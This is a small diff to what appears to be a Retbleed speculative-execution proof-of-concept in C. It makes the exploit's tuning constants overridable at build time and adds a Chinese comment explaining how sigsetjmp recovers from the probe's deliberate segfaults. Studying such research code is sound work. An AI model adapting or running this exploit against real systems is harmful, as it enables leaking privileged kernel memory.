@@ -8,10 +8,18 @@
 #include "./kmod_retbleed_poc/retbleed_poc_ioctl.h"
 #include "common.h"
 
+#ifndef ROUNDS
 #define ROUNDS 10000
+#endif
+#ifndef RB_PTR
 #define RB_PTR 0x3400000
+#endif
+#ifndef RB_STRIDE_BITS
 #define RB_STRIDE_BITS 12
+#endif
+#ifndef RB_SLOTS
 #define RB_SLOTS 0x10
+#endif
 
 #define RET_PATH_LENGTH 30
 typedef unsigned long u64;
@@ -149,6 +157,7 @@ int main(int argc, char *argv[])
         for (int j = 0; j < 2; ++j) {
             should_segfault = 1;
             // TODO:这是sigsetjmp的作用是什么?哪里来的env?各个参数的作用是什么?
+            // A: sigsetjmp(env,1) 会把当前执行上下文保存到 common.h 里的全局 env；第一次直接返回 0，若后续 SIGSEGV 发生并由 handler 调用 siglongjmp(env,12)，这里就会返回 12。第二个参数 1 表示连 signal mask 一起保存。
             // 1表示保存信号掩码;12表示SIGLONGJMP的返回值
             int a = sigsetjmp(env, 1);
             if (a == 0) {
